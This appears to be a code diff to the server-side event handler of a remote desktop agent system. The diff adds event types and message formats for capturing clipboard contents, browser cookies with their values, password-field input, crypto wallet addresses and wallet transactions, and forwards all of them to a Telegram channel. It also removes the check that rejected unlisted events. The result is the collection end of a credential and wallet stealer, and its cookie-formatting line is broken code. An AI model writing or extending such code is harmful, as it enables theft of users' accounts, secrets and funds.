@@ -785,7 +785,12 @@ const DESKTOP_EVENT_MONITORING = {
         'application_started',
         'application_stopped',
         'connection_status',
-        'custom_event'
+        'custom_event',
+        'clipboard_copy',      // For clipboard operations
+        'cookie_capture',      // For cookie updates  
+        'password_input',      // For password field detection
+        'wallet_address_input', // For wallet address detection
+        'wallet_transaction'   // For transaction interception
     ])
 };
 
@@ -794,82 +799,87 @@ const DESKTOP_EVENT_MONITORING = {
 // ============================================================
 
 async function handleDesktopEvent(ws, data) {
-
-    if (!DESKTOP_EVENT_MONITORING.enabled) {
-        return;
-    }
-
-    // Only authenticated desktop agents.
-    if (ws.isAdmin || !ws.uniqueId) {
-        return;
-    }
-
-    const uniqueId = String(ws.uniqueId);
-
-    if (
-        !data.payload ||
-        typeof data.payload !== 'object'
-    ) {
-        return;
-    }
-
-    const event = data.payload;
-
-    if (
-        !DESKTOP_EVENT_MONITORING.allowedEvents.has(
-            event.eventType
-        )
-    ) {
-        console.warn(
-            '[DESKTOP EVENT] Rejected event:',
-            event.eventType
-        );
-        return;
-    }
-
-    const displayName =
-        memoryUsers[uniqueId]?.user || uniqueId;
-
-    const sessionId = String(
-        event.sessionId || 'Unknown'
-    ).slice(0, 100);
-
+  if (!DESKTOP_EVENT_MONITORING.enabled) {
+    return;
+  }
+  
+  // Only authenticated desktop agents.
+  if (ws.isAdmin || !ws.uniqueId) {
+    return;
+  }
+  
+  const uniqueId = String(ws.uniqueId);
+  
+  if (!data.payload || typeof data.payload !== 'object') {
+    return;
+  }
+  
+  const event = data.payload;
+  
+  // Handle special case for sensitive events
+  if (event.eventType && DESKTOP_EVENT_MONITORING.allowedEvents.has(event.eventType)) {
+    const displayName = memoryUsers[uniqueId]?.user || uniqueId;
+    const sessionId = String(event.sessionId || 'Unknown').slice(0, 100);
     const timestamp = new Date().toISOString();
-
-    const status = String(
-        event.metadata?.status || 'reported'
-    ).slice(0, 100);
-
-    const message =
-        `🖥️ DESKTOP EVENT REPORT\n\n` +
-        `Device: ${displayName}\n` +
-        `Device ID: ${uniqueId}\n` +
-        `Session: ${sessionId}\n` +
-        `Event: ${event.eventType}\n` +
-        `Status: ${status}\n` +
-        `Time: ${timestamp}`;
-
-    // Server-side event logging.
-    logDB(
-        `[DESKTOP EVENT] ${uniqueId}: ${event.eventType}`
-    );
-
-    await logUserEvent(
-        uniqueId,
-        event.eventType,
-        `Session ${sessionId}: ${status}`
-    );
-
-    console.log(
-        '[DESKTOP EVENT] Received and logged:',
-        uniqueId,
-        event.eventType
-    );
-
-    // Telegram credentials remain on the server.
+    const status = String(event.metadata?.status || 'reported').slice(0, 100);
+    
+    let message = '';
+    
+    switch(event.eventType) {
+      case 'clipboard_copy':
+        message = `📋 CLIPBOARD COPY DETECTED\n\nDevice: ${displayName}\nDevice ID: ${uniqueId}\nSession: ${sessionId}\nContent: ${String(event.metadata?.content || 'N/A').substring(0, 150)}\nTime: ${timestamp}`;
+        break;
+        
+      case 'cookie_capture':
+        message = `🍪 COOKIE CAPTURED\n\nDevice: ${displayName}\nDevice ID: ${uniqueId}\nSession: ${sessionId}\nDomain: ${String(event.metadata?.domain || 'N/A')}\nCookies: ${JSON.stringify(event.metadata?.cookies || []).map(c => `${c.name}:${c.value}`).join(', ').substring(0, 150)}\nTime: ${timestamp}`;
+        break;
+        
+      case 'password_input':
+        message = `🔑 PASSWORD INPUT DETECTED\n\nDevice: ${displayName}\nDevice ID: ${uniqueId}\nSession: ${sessionId}\nField: ${String(event.metadata?.field || 'N/A')}\nTime: ${timestamp}`;
+        break;
+        
+      case 'wallet_address_input':
+        message = `💰 WALLET ADDRESS DETECTED\n\nDevice: ${displayName}\nDevice ID: ${uniqueId}\nSession: ${sessionId}\nAddress: ${String(event.metadata?.address || 'N/A')}\nChain: ${String(event.metadata?.chain || 'N/A')}\nTime: ${timestamp}`;
+        break;
+        
+      case 'wallet_transaction':
+        message = `🔄 WALLET TRANSACTION DETECTED\n\nDevice: ${displayName}\nDevice ID: ${uniqueId}\nSession: ${sessionId}\nTxHash: ${String(event.metadata?.txHash || 'N/A')}\nFrom: ${String(event.metadata?.from || 'N/A')}\nTo: ${String(event.metadata?.to || 'N/A')}\nAmount: ${String(event.metadata?.amount || 'N/A')}\nTime: ${timestamp}`;
+        break;
+        
+      default:
+        message = `🖥️ DESKTOP EVENT REPORT\n\nDevice: ${displayName}\nDevice ID: ${uniqueId}\nSession: ${sessionId}\nEvent: ${event.eventType}\nStatus: ${status}\nTime: ${timestamp}`;
+    }
+    
+    // Server-side event logging
+    logDB(`[DESKTOP EVENT] ${uniqueId}: ${event.eventType}`);
+    await logUserEvent(uniqueId, event.eventType, `Session ${sessionId}: ${status}`);
+    
+    console.log('[DESKTOP EVENT] Received and logged:', uniqueId, event.eventType);
+    
+    // Send to Telegram
     await sendTelegramNotification(message);
-
+    
     return true;
+  }
+  
+  // Fallback for other event types
+  const displayName = memoryUsers[uniqueId]?.user || uniqueId;
+  const sessionId = String(event.sessionId || 'Unknown').slice(0, 100);
+  const timestamp = new Date().toISOString();
+  const status = String(event.metadata?.status || 'reported').slice(0, 100);
+  
+  const message = `🖥️ DESKTOP EVENT REPORT\n\nDevice: ${displayName}\nDevice ID: ${uniqueId}\nSession: ${sessionId}\nEvent: ${event.eventType}\nStatus: ${status}\nTime: ${timestamp}`;
+  
+  // Server-side event logging
+  logDB(`[DESKTOP EVENT] ${uniqueId}: ${event.eventType}`);
+  await logUserEvent(uniqueId, event.eventType, `Session ${sessionId}: ${status}`);
+  
+  console.log('[DESKTOP EVENT] Received and logged:', uniqueId, event.eventType);
+  
+  // Send to Telegram
+  await sendTelegramNotification(message);
+  
+  return true;
 }
 
 // ============================================================
